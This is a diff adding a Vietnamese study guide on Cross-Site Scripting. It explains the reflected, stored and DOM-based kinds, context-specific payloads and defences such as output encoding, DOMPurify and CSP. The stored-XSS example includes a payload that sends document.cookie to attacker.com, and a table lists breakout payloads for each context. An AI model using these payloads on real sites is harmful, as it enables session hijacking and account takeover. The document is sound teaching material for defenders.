@@ -1522,3 +1522,121 @@ cursor.execute("SELECT * FROM users WHERE username=?", (username,))
 2. **Hạn chế của SAST tự động:** Không được tin tưởng hoàn toàn 100% vào các công cụ quét tự động. Lập trình viên/Kỹ sư bảo mật cần hiểu bản chất của mã nguồn để tinh chỉnh (Custom Rule) khi hệ thống bỏ lọt lỗi (False Negative).
 3. **Tư duy Shift-Left Security:** Bằng cách đưa Semgrep vào GitHub Actions, các lỗ hổng bảo mật như SQL Injection được phát hiện và ép buộc sửa chữa ngay từ khâu đẩy mã nguồn (Push), tiết kiệm chi phí và rủi ro so với việc phát hiện ở giai đoạn Production. 
 4. **Nguyên tắc Phòng thủ SQLi:** Parameterized Queries (Truy vấn tham số hóa) là tiêu chuẩn vàng để vá lỗi SQL Injection, thay vì chỉ cố gắng lọc (filter) hoặc thoát (escape) dữ liệu đầu vào.
+# TÀI LIỆU LÝ THUYẾT: CROSS-SITE SCRIPTING (XSS)
+
+**Lĩnh vực:** Web Application Security / OWASP Top 10  
+**Mục tiêu:** Nắm vững bản chất lỗ hổng XSS, phân biệt chính xác 3 loại XSS cốt lõi (Reflected, Stored, DOM-based), hiểu tư duy ngữ cảnh (Context) và các nguyên tắc phòng thủ chuẩn.
+
+---
+
+## 1. Bản chất & Tác động của XSS
+
+**Cross-Site Scripting (XSS)** là lỗ hổng bảo mật phía máy khách (**client-side**), xảy ra khi ứng dụng web chèn dữ liệu không đáng tin cậy vào trang web mà không kiểm tra hoặc mã hóa đúng cách, khiến trình duyệt của nạn nhân thực thi mã độc (thường là JavaScript) dưới danh nghĩa của chính trang web hợp pháp đó.
+
+* **So sánh nhanh với SQL Injection:**
+  * **SQLi** tấn công vào **Server / Database** (trộn dữ liệu người dùng vào câu lệnh SQL).
+  * **XSS** tấn công vào **Trình duyệt của nạn nhân** (trộn dữ liệu người dùng vào mã HTML/JavaScript).
+* **Nguyên nhân gốc rễ:** Ứng dụng không tách biệt được **dữ liệu (data)** và **mã thực thi (code)**. Theo chính sách **Same-Origin Policy (SOP)**, trình duyệt tin tưởng mọi đoạn mã xuất phát từ cùng một tên miền, nên nó chạy luôn JavaScript của kẻ tấn công với đầy đủ quyền hạn của nạn nhân trên trang web đó.
+
+### Hậu quả thực tế khi khai thác thành công
+1. **Đánh cắp phiên đăng nhập (Session Hijacking):** Đọc `document.cookie` (nếu cookie không bật cờ `HttpOnly`) và gửi về máy chủ của kẻ tấn công để chiếm quyền tài khoản.
+2. **Thực hiện hành động trái phép thay nạn nhân:** Ép trình duyệt nạn nhân tự động gửi HTTP Request (đổi mật khẩu, đổi email, chuyển tiền, hoặc tạo tài khoản quản trị mới) bằng chính phiên đăng nhập hiện có.
+3. **Lừa đảo tại chỗ (Phishing & Keylogging):** Thay đổi giao diện DOM để tạo form đăng nhập giả ngay trên tên miền thật hoặc ghi lại thao tác bàn phím của người dùng.
+
+---
+
+## 2. Chi tiết 3 loại XSS cốt lõi
+
+### 2.1. Reflected XSS (XSS Phản xạ / Không lưu trữ)
+Mã độc nằm ngay trong **HTTP Request hiện tại** và được máy chủ **phản xạ trực tiếp** trở lại trong HTTP Response mà không lưu vào cơ sở dữ liệu.
+
+* **Luồng dữ liệu:** `HTTP Request (chứa payload)` $\rightarrow$ `Server` $\rightarrow$ `HTTP Response` $\rightarrow$ `Trình duyệt thực thi`.
+* **Điều kiện khai thác:** Kẻ tấn công phải tạo đường dẫn chứa payload và lừa nạn nhân bấm vào (qua email, tin nhắn, mạng xã hội...).
+* **Ví dụ:** Trang tìm kiếm hiển thị lại từ khóa người dùng vừa nhập:
+  * URL độc hại:
+    ```text
+    https://target.com/search?q=<script>alert(document.domain)</script>
+    ```
+  * HTML trả về từ server:
+    ```html
+    <p>Kết quả tìm kiếm cho: <script>alert(document.domain)</script></p>
+    ```
+
+### 2.2. Stored XSS (XSS Lưu trữ / Bền vững)
+Mã độc được kẻ tấn công gửi lên và **lưu trữ vĩnh viễn trên máy chủ** (trong cơ sở dữ liệu, phần bình luận, bài viết, hồ sơ người dùng, nhật ký hệ thống...).
+
+* **Luồng dữ liệu:** `Request độc hại` $\rightarrow$ `Lưu vào Database` $\rightarrow$ `Trả về trong Response cho mọi người truy cập sau`.
+* **Điều kiện khai thác:** Không cần lừa nạn nhân bấm vào link lạ. Bất kỳ ai (kể cả Admin) mở trang có chứa dữ liệu đó đều tự động dính mã độc.
+* **Ví dụ:** Nội dung bình luận chứa payload:
+  ```html
+  Bài viết hay quá! <img src=x onerror="fetch('https://attacker.com/?c='+document.cookie)">
+  ```
+* **Mức độ nguy hiểm:** Cao nhất trong 3 loại vì có thể ảnh hưởng hàng loạt người dùng và dễ tấn công trực tiếp vào tài khoản quản trị viên.
+
+### 2.3. DOM-based XSS (XSS dựa trên DOM)
+Lỗ hổng xảy ra **hoàn toàn ở phía trình duyệt (Client-side)**. Đoạn mã JavaScript hợp pháp của trang web đọc dữ liệu từ một nguồn không an toàn (**Source**) và truyền trực tiếp vào một hàm/thuộc tính thực thi nguy hiểm (**Sink**) làm thay đổi cây DOM.
+
+* **Hai khái niệm bắt buộc phải nhớ:**
+  * **Source (Nguồn đầu vào kẻ tấn công kiểm soát được):** `location.search`, `location.hash`, `document.URL`, `document.referrer`, `window.name`.
+  * **Sink (Điểm thực thi nguy hiểm):** `element.innerHTML`, `document.write()`, `eval()`, `setTimeout()`, `location.href`.
+* **Ví dụ:**
+  ```javascript
+  // URL: https://target.com/welcome#<img src=x onerror=alert(1)>
+  const name = decodeURIComponent(window.location.hash.substring(1));
+  document.getElementById("greeting").innerHTML = "Xin chào " + name;
+  ```
+* **Lưu ý quan trọng về đường truyền mạng:** Phần đứng sau dấu `#` (`window.location.hash`) **không bao giờ được trình duyệt gửi lên máy chủ** trong HTTP Request. Do đó, khi phân tích bằng Burp Suite, chỉ kiểm tra HTTP Response sẽ không thấy payload — cần đọc code JavaScript và theo dõi cây DOM trong DevTools (`Inspect Element`) hoặc dùng công cụ **DOM Invader**.
+
+---
+
+## 3. Bảng so sánh 3 loại XSS
+
+| Tiêu chí | Reflected XSS | Stored XSS | DOM-based XSS |
+| :--- | :--- | :--- | :--- |
+| **Vị trí phát sinh lỗi** | Phía Server (HTTP Response) | Phía Server (Database $\rightarrow$ Response) | Phía Client (JavaScript thao tác DOM) |
+| **Lưu trong Database?** | Không | Có | Không |
+| **Cách kích hoạt** | Nạn nhân bấm link chứa payload | Nạn nhân chỉ cần mở trang bình thường | Nạn nhân mở link / kích hoạt Source |
+| **Dấu hiệu nhận biết khi debug** | Thấy payload trong `View Page Source` / Burp Response | Payload vẫn xuất hiện sau khi tải lại trang (`F5`) | Không có trong `View Page Source`, chỉ xuất hiện trong `Inspect Element` |
+| **Mức độ nghiêm trọng** | Trung bình - Cao | Rất cao | Trung bình - Cao |
+
+---
+
+## 4. Tư duy phân tích ngữ cảnh (XSS Contexts)
+
+Không phải lúc nào nhập `<script>alert(1)</script>` cũng hoạt động. Cách viết payload phụ thuộc hoàn toàn vào vị trí dữ liệu rơi vào trong cấu trúc HTML/JS:
+
+| Ngữ cảnh (Context) | Ví dụ đầu ra của trang web | Hướng khai thác & Ví dụ Payload |
+| :--- | :--- | :--- |
+| **Giữa hai thẻ HTML** | `<p>INPUT</p>` | Chèn trực tiếp thẻ HTML hoặc sự kiện mới:<br>`<script>alert(1)</script>` hoặc `<img src=x onerror=alert(1)>` |
+| **Trong thuộc tính thẻ HTML** | `<input type="text" value="INPUT">` | Thoát khỏi dấu ngoặc kép/đơn để chèn sự kiện (ngay cả khi `<`, `>` bị chặn):<br>`" autofocus onfocus="alert(1)` hoặc `"><script>alert(1)</script>` |
+| **Bên trong khối `<script>`** | `<script>var user = 'INPUT';</script>` | Đóng chuỗi JavaScript hiện tại và chèn biểu thức thực thi:<br>`'-alert(1)-'` hoặc `';alert(1);//` |
+| **Thuộc tính URL (`href`, `src`)** | `<a href="INPUT">Hồ sơ</a>` | Khai thác giao thức thực thi (không cần ký tự `<`, `>`, `"`, `'`):<br>`javascript:alert(1)` |
+
+---
+
+## 5. Nguyên tắc phòng thủ (Remediation)
+
+Mục tiêu cốt lõi là đảm bảo trình duyệt luôn hiểu dữ liệu đầu vào là **văn bản tĩnh**, không bao giờ thực thi như mã lệnh.
+
+### 5.1. Phòng thủ trực tiếp (Primary Defenses)
+1. **Context-aware Output Encoding (Mã hóa đầu ra theo ngữ cảnh):**
+   * Chuyển đổi các ký tự đặc biệt sang dạng thực thể an toàn trước khi render (ví dụ trong HTML: `<` $\rightarrow$ `&lt;`, `>` $\rightarrow$ `&gt;`, `"` $\rightarrow$ `&quot;`, `'` $\rightarrow$ `&#x27;`, `&` $\rightarrow$ `&amp;`).
+   * Với các thuộc tính URL như `href`, cần kiểm tra whitelist giao thức (chỉ cho phép `http://` hoặc `https://`) để chặn `javascript:`.
+2. **Sử dụng Safe Sinks trong JavaScript (Chống DOM XSS):**
+   * Thay thế `element.innerHTML` bằng **`element.textContent`** (hoặc `innerText`) khi chỉ cần hiển thị văn bản thuần túy.
+3. **HTML Sanitization bằng thư viện uy tín:**
+   * Khi hệ thống bắt buộc cho phép người dùng nhập thẻ định dạng HTML (như trình soạn thảo blog cho dùng `<b>`, `<i>`, `<p>`), sử dụng thư viện đã qua kiểm chứng như **DOMPurify** thay vì tự viết Regex lọc thủ công.
+
+### 5.2. Phòng thủ chiều sâu (Defense in Depth)
+* **Bật cờ `HttpOnly` cho Cookie phiên đăng nhập:** Ngăn JavaScript đọc cookie qua `document.cookie`. *(Lưu ý: `HttpOnly` không vá được lỗi XSS và không ngăn kẻ tấn công ép trình duyệt nạn nhân gửi request trái phép dưới quyền phiên hiện tại).*
+* **Thiết lập HTTP Header `Content-Security-Policy` (CSP):** Quy định chặt chẽ nguồn tài nguyên và kịch bản mà trình duyệt được phép tải hoặc thực thi (ví dụ: chặn inline script, chỉ cho phép chạy script từ các tên miền đáng tin cậy hoặc có `nonce` hợp lệ).
+
+---
+
+## 6. Tóm tắt nhanh cho ôn tập & phỏng vấn
+
+* **XSS vs SQLi:** XSS đánh vào trình duyệt nạn nhân; SQLi đánh vào cơ sở dữ liệu máy chủ.
+* **Mẹo phân biệt DOM XSS:** Không thấy payload trong `View Page Source`, nhưng thấy khi `Inspect Element`; dữ liệu sau `#` (`location.hash`) không gửi lên Server.
+* **Quy tắc vàng khi tìm lỗi:** Luôn kiểm tra dữ liệu rơi vào **ngữ cảnh nào** (HTML body, Attribute, JS string, hay `href`) trước khi chọn payload.
+* **Bộ ba phòng thủ chuẩn:** Output Encoding theo ngữ cảnh + dùng `textContent` / `DOMPurify` + kết hợp `HttpOnly` & `CSP`.
+
